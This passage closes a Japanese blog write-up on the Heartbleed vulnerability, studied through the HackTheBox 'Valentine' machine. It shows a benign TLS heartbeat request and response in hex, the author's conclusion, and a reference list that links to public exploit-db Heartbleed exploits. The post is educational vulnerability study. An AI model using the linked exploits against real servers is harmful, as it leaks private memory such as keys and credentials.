+&gt;&gt;&gt; <span style="color:var(--astro-code-token-function)">TLS</span> <span style="color:var(--astro-code-token-constant)">1.2</span>  [length <span style="color:var(--astro-code-token-string)">0025],</span> <span style="color:var(--astro-code-token-string)">HeartbeatRequest</span>
+    <span style="color:var(--astro-code-token-function)">01</span> <span style="color:var(--astro-code-token-constant)">00</span> <span style="color:var(--astro-code-token-constant)">12</span> <span style="color:var(--astro-code-token-constant)">00</span> <span style="color:var(--astro-code-token-constant)">00</span> <span style="color:var(--astro-code-token-constant)">87</span> <span style="color:var(--astro-code-token-constant)">59</span> <span style="color:var(--astro-code-token-string)">cd</span> <span style="color:var(--astro-code-token-string)">ed</span> <span style="color:var(--astro-code-token-string)">cf</span> <span style="color:var(--astro-code-token-string)">e6</span> <span style="color:var(--astro-code-token-constant)">27</span> <span style="color:var(--astro-code-token-constant)">84</span> <span style="color:var(--astro-code-token-constant)">05</span> <span style="color:var(--astro-code-token-string)">2c</span> <span style="color:var(--astro-code-token-string)">2c</span>
+    <span style="color:var(--astro-code-token-function)">47</span> <span style="color:var(--astro-code-token-string)">5a</span> <span style="color:var(--astro-code-token-constant)">51</span> <span style="color:var(--astro-code-token-string)">7f</span> <span style="color:var(--astro-code-token-string)">d9</span> <span style="color:var(--astro-code-token-string)">e5</span> <span style="color:var(--astro-code-token-constant)">51</span> <span style="color:var(--astro-code-token-string)">a8</span> <span style="color:var(--astro-code-token-constant)">47</span> <span style="color:var(--astro-code-token-string)">f7</span> <span style="color:var(--astro-code-token-constant)">01</span> <span style="color:var(--astro-code-token-constant)">24</span> <span style="color:var(--astro-code-token-constant)">35</span> <span style="color:var(--astro-code-token-constant)">54</span> <span style="color:var(--astro-code-token-string)">f1</span> <span style="color:var(--astro-code-token-string)">3d</span>
+    <span style="color:var(--astro-code-token-function)">b6</span> <span style="color:var(--astro-code-token-constant)">25</span> <span style="color:var(--astro-code-token-string)">bf</span> <span style="color:var(--astro-code-token-constant)">64</span> <span style="color:var(--astro-code-token-string)">cb</span>
+<span style="color:var(--astro-code-token-keyword)">&lt;&lt;&lt;</span> <span style="color:var(--astro-code-token-string)">TLS</span> 1.2  [length 0025], HeartbeatResponse
+    <span style="color:var(--astro-code-token-function)">02</span> <span style="color:var(--astro-code-token-constant)">00</span> <span style="color:var(--astro-code-token-constant)">12</span> <span style="color:var(--astro-code-token-constant)">00</span> <span style="color:var(--astro-code-token-constant)">00</span> <span style="color:var(--astro-code-token-constant)">87</span> <span style="color:var(--astro-code-token-constant)">59</span> <span style="color:var(--astro-code-token-string)">cd</span> <span style="color:var(--astro-code-token-string)">ed</span> <span style="color:var(--astro-code-token-string)">cf</span> <span style="color:var(--astro-code-token-string)">e6</span> <span style="color:var(--astro-code-token-constant)">27</span> <span style="color:var(--astro-code-token-constant)">84</span> <span style="color:var(--astro-code-token-constant)">05</span> <span style="color:var(--astro-code-token-string)">2c</span> <span style="color:var(--astro-code-token-string)">2c</span>
+    <span style="color:var(--astro-code-token-function)">47</span> <span style="color:var(--astro-code-token-string)">5a</span> <span style="color:var(--astro-code-token-constant)">51</span> <span style="color:var(--astro-code-token-string)">7f</span> <span style="color:var(--astro-code-token-string)">d9</span> <span style="color:var(--astro-code-token-constant)">67</span> <span style="color:var(--astro-code-token-string)">e6</span> <span style="color:var(--astro-code-token-constant)">79</span> <span style="color:var(--astro-code-token-constant)">58</span> <span style="color:var(--astro-code-token-string)">b7</span> <span style="color:var(--astro-code-token-string)">b9</span> <span style="color:var(--astro-code-token-constant)">46</span> <span style="color:var(--astro-code-token-string)">f0</span> <span style="color:var(--astro-code-token-constant)">82</span> <span style="color:var(--astro-code-token-string)">b6</span> <span style="color:var(--astro-code-token-constant)">76</span>
+    <span style="color:var(--astro-code-token-function)">a5</span> <span style="color:var(--astro-code-token-string)">cb</span> <span style="color:var(--astro-code-token-constant)">75</span> <span style="color:var(--astro-code-token-string)">d1</span> <span style="color:var(--astro-code-token-string)">1a</span>
+<span style="color:var(--astro-code-token-function)">read</span> <span style="color:var(--astro-code-token-string)">R</span> <span style="color:var(--astro-code-token-string)">BLOCK</span>
+</code></pre>
+<p>上記のように、<code>01</code>で始まる<code>00 12</code>バイトのデータを送信し、サーバから<code>02</code>で始まる、全く同じデータを持つハートビート応答を受け取っていることがわかります 。</p>
+<h2 id="まとめ">まとめ</h2>
+<p>HackTheBoxで初めて解いたマシン、Valentineより、Heartbleedの脆弱性について深堀してみました。</p>
+<p>何も理解できないまま、何となく既存のエクスプロイトコードを実行して解いてしまったのがずっと心残りだったので、今回学びなおすことができてよかったです。</p>
+<p>OpenSSLのソースコードを初めて読んだり、SSLコネクションの詳細について腰を据えて学びなおすことができたので非常に勉強になりました。</p>
+<p>今後もテーマを決めて解説記事を書くようなことは続けていけたらと思います。</p>
+<h2 id="参考情報">参考情報</h2>
+<h3 id="book">BOOK</h3>
+<ul>
+<li><a href="https://amzn.to/3fGQ9h0">プロフェッショナルSSL/TLS</a></li>
+<li><a href="https://amzn.to/3du5b7h">マスタリングTCP/IP　入門編（第6版）</a></li>
+</ul>
+<h3 id="web">WEB</h3>
+<ul>
+<li><a href="https://xtech.nikkei.com/it/atcl/column/16/041400084/041400003/">図解でわかるHeartBleed | 日経クロステック（xTECH）</a></li>
+<li><a href="https://www.tiger1997.jp/report/activity/securityreport_20140410.html">OpenSSLのHeartbleed脆弱性(CVE-2014-0160)</a></li>
+<li><a href="https://www.exploit-db.com/exploits/32745">OpenSSL TLS Heartbeat Extension - 'Heartbleed' Memory Disclosure - Multiple remote Exploit</a></li>
+<li><a href="https://www.ipa.go.jp/security/ciadr/vul/20140408-openssl.html">更新：OpenSSL の脆弱性対策について(CVE-2014-0160)：IPA 独立行政法人 情報処理推進機構</a></li>
+<li><a href="https://github.com/openssl/openssl">openssl/openssl: TLS/SSL and crypto library</a></li>
+<li><a href="https://qiita.com/yukitsukai47/items/e59407abd1e76fa48a24">Hack The Box[Valentine] -Writeup- - Qiita</a></li>
+<li><a href="https://stackabuse.com/heartbleed-bug-explained/">Heartbleed Bug Explained</a></li>
+<li><a href="https://www.jpcert.or.jp/sc-rules/c-arr33-c.html">ARR33-C. コピーは必ず十分なサイズの記憶領域に対して行われることを保証する</a></li>
+<li><a href="https://ota42y.com/blog/2014/11/08/size-t/">size_tは環境によって定義が変わるという話 - おおたの物置</a></li>
+<li><a href="https://www.exploit-db.com/exploits/32764">OpenSSL 1.0.1f TLS Heartbeat Extension - 'Heartbleed' Memory Disclosure (Multiple SSL/TLS Versions) - Multiple remote Exploit</a></li>
+<li><a href="https://www.cisco.com/c/en/us/support/docs/security-vpn/secure-socket-layer-ssl/116181-technote-product-00.html">SSL Introduction with Sample Transaction and Packet Exchange - Cisco</a></li>
+<li><a href="https://qiita.com/n-i-e/items/41673fd16d7bd1189a29">SSL/TLS（SSL3.0～TLS1.2）のハンドシェイクを復習する - Qiita</a></li>
+<li><a href="https://qiita.com/silverskyvicto/items/dca3d4b985829b4b5f1f">OpenSSL をソースからビルドする - Qiita</a></li>
+<li><a href="https://devblogs.microsoft.com/oldnewthing/20171113-00/?p=97386">On memory allocations larger than 64KB on 16-bit Windows | The Old New Thing</a></li>
+</ul>
+</div><section class="comments" aria-labelledby="comments-title" data-astro-cid-nuen6n26><div class="comments-heading" data-astro-cid-nuen6n26><h2 id="comments-title" data-astro-cid-nuen6n26><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-message-square" aria-hidden="true" data-astro-cid-nuen6n26="true"><path d="M22 17a2 2 0 0 1-2 2H6.828a2 2 0 0 0-1.414.586l-2.202 2.202A.71.71 0 0 1 2 21.286V5a2 2 0 0 1 2-2h16a2 2 0 0 1 2 2z"></path></svg>コメント</h2><a href="https://github.com/kash1064/Kaeru-no-Himitsukichi-Public/discussions" lang="en" data-astro-cid-nuen6n26>GitHub Discussions <svg xmlns="http://www.w3.org/2000/svg" width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up-right" aria-hidden="true" data-astro-cid-nuen6n26="true"><path d="M7 7h10v10"></path><path d="M7 17 17 7"></path></svg></a></div><p data-astro-cid-nuen6n26>コメントの投稿には GitHub へのログインが必要です。</p><div id="comments" class="giscus" data-repo="kash1064/Kaeru-no-Himitsukichi-Public" data-repo-id="R_kgDOIVBBDA" data-category="Announcements" data-category-id="DIC_kwDOIVBBDM4C7HMf" data-mapping="specific" data-term="hackthebox-linux-valentine" data-strict="1" data-lang="ja" data-reactions-enabled="1" data-emit-metadata="0" data-input-position="top" data-loading="lazy" data-astro-cid-nuen6n26></div></section><script type="module">var e=document.documentElement,t=`https://giscus.app`,n=()=>e.dataset.theme===`dark`?`dark_dimmed`:`light`;document.querySelectorAll(`.comments .giscus`).forEach(r=>{function i(){r.querySelector(`iframe`)?.contentWindow?.postMessage({giscus:{setConfig:{theme:n()}}},t)}function a(n){n.origin===t&&n.data?.giscus?.resizeHeight&&n.source===r.querySelector(`iframe`)?.contentWindow&&(window.removeEventListener(`message`,a),i(),new MutationObserver(i).observe(e,{attributeFilter:[`data-theme`]}))}window.addEventListener(`message`,a);let o=document.createElement(`script`);o.src=t+`/client.js`,o.async=!0,o.crossOrigin=`anonymous`,Object.assign(o.dataset,r.dataset,{theme:n()}),o.onerror=()=>{window.removeEventListener(`message`,a),r.textContent=e.lang===`en`?`Could not load comments.`:`コメントを読み込めませんでした。`},r.after(o)});</script></article></main><footer class="site-footer" data-astro-cid-nns7i3if><div class="wrap" data-astro-cid-nns7i3if><section class="footer-profile" aria-label="著者プロフィール" data-astro-cid-nns7i3if><img class="site-icon" src="/icon.png" width="88" height="88" alt="" loading="lazy" data-astro-cid-nns7i3if><div class="identity" data-astro-cid-nns7i3if><h2 lang="ja" data-astro-cid-nns7i3if>かしわば</h2><span data-astro-cid-nns7i3if>@kash1064</span></div><p data-astro-cid-nns7i3if>リバースエンジニアは廃業しローカル LLM 屋を目指しています。WinDbg と AntiVirus が好き。</p><a class="more" href="/about/" lang="en" data-astro-cid-nns7i3if>Profile <svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-right" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M5 12h14"></path><path d="m12 5 7 7-7 7"></path></svg></a></section><nav class="footer-links" aria-label="Links" lang="en" data-astro-cid-nns7i3if><h2 data-astro-cid-nns7i3if>Links</h2><a href="https://github.com/kash1064" rel="me" data-astro-cid-nns7i3if>GitHub <svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up-right" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M7 7h10v10"></path><path d="M7 17 17 7"></path></svg></a><a href="https://x.com/kash1064" rel="me" data-astro-cid-nns7i3if>X <svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up-right" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M7 7h10v10"></path><path d="M7 17 17 7"></path></svg></a><a href="/rss.xml" data-astro-cid-nns7i3if>RSS <svg xmlns="http://www.w3.org/2000/svg" width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-rss" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M4 11a9 9 0 0 1 9 9"></path><path d="M4 4a16 16 0 0 1 16 16"></path><circle cx="5" cy="19" r="1"></circle></svg></a></nav><div class="footer-base" data-astro-cid-nns7i3if><a href="/" class="copyright" lang="ja" data-astro-cid-nns7i3if>© 2026 かえるのひみつきち</a><a href="#top" lang="en" data-astro-cid-nns7i3if>Back to top <svg xmlns="http://www.w3.org/2000/svg" width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="m5 12 7-7 7 7"></path><path d="M12 19V5"></path></svg></a></div></div></footer><dialog id="search" aria-label="記事を検索" data-index="/search.json"><div class="search-box"><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-search" aria-hidden="true"><path d="m21 21-4.34-4.34"></path><circle cx="11" cy="11" r="8"></circle></svg><input autofocus type="search" aria-label="キーワード" placeholder="記事タイトル・概要・タグを検索"><form method="dialog"><button class="icon-button" aria-label="閉じる"><svg xmlns="http://www.w3.org/2000/svg" width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-x" aria-hidden="true"><path d="M18 6 6 18"></path><path d="m6 6 12 12"></path></svg></button></form></div><p class="search-status" role="status"></p><div class="results"></div></dialog><script type="module">var e=document.documentElement,t=document.querySelector(`.theme`);t.setAttribute(`aria-pressed`,String(e.dataset.theme===`dark`)),t.onclick=()=>{e.dataset.theme=e.dataset.theme===`dark`?`light`:`dark`,t.setAttribute(`aria-pressed`,String(e.dataset.theme===`dark`));try{localStorage.setItem(`theme`,e.dataset.theme)}catch{}};var n=document.querySelector(`.nav-toggle`),r=document.querySelector(`nav`);function i(e){r.classList.toggle(`open`,e),n.setAttribute(`aria-expanded`,String(e))}n.onclick=()=>i(!r.classList.contains(`open`)),document.addEventListener(`click`,e=>{e.target instanceof Node&&!n.contains(e.target)&&i(!1)});var a=document.querySelector(`#search`),o=a.querySelector(`input`),s=a.querySelector(`.results`),c=a.querySelector(`.search-status`),l=e.lang===`en`,u,d=e=>e.normalize(`NFKC`).toLowerCase();function f(){if(!u)return;let e=d(o.value).trim().split(/\s+/),t=u.filter(t=>{let n=d([t.title,t.description,...t.tags].join(` `));return e.every(e=>n.includes(e))});c.textContent=l?`${t.length} results`:`${t.length} 件の記事`,s.replaceChildren(...t.map(e=>{let t=document.createElement(`a`);t.href=e.url,t.textContent=e.title;let n=document.createElement(`small`);return n.textContent=[e.date,...e.tags].join(` · `),t.append(n),t})),s.scrollTop=0}async function p(){if(i(!1),a.showModal(),o.focus(),!u){c.textContent=l?`Loading…`:`読み込み中…`;try{let e=await fetch(a.dataset.index);if(!e.ok)throw Error();u=await e.json(),f()}catch{c.textContent=l?`Could not load the article index.`:`記事を読み込めませんでした。`}}}document.querySelector(`.search-opener`).onclick=p,a.addEventListener(`click`,e=>{e.target===a&&a.close()}),o.oninput=f,o.onkeydown=e=>{e.key===`Enter`&&!e.isComposing&&s.querySelector(`a`)?.click()},document.addEventListener(`keydown`,e=>{e.key===`Escape`&&i(!1),e.key!==`/`||a.open||e.ctrlKey||e.metaKey||e.target instanceof HTMLElement&&e.target.closest(`input, textarea, select, [contenteditable]`)||(e.preventDefault(),p())});</script></body></html><script type="module">document.querySelectorAll(`.prose pre`).forEach(e=>{let t=document.createElement(`button`),n=document.documentElement.lang===`en`,r=n?`Copy`:`コピー`;t.textContent=r,t.onclick=async()=>{try{await navigator.clipboard.writeText(e.querySelector(`code`)?.textContent||``),t.textContent=n?`Copied`:`コピーしました`}catch{t.textContent=n?`Copy failed`:`コピーできませんでした`}setTimeout(()=>t.textContent=r,1800)};let i=document.createElement(`div`);i.className=`code-block`,e.replaceWith(i),i.append(t,e)});</script>
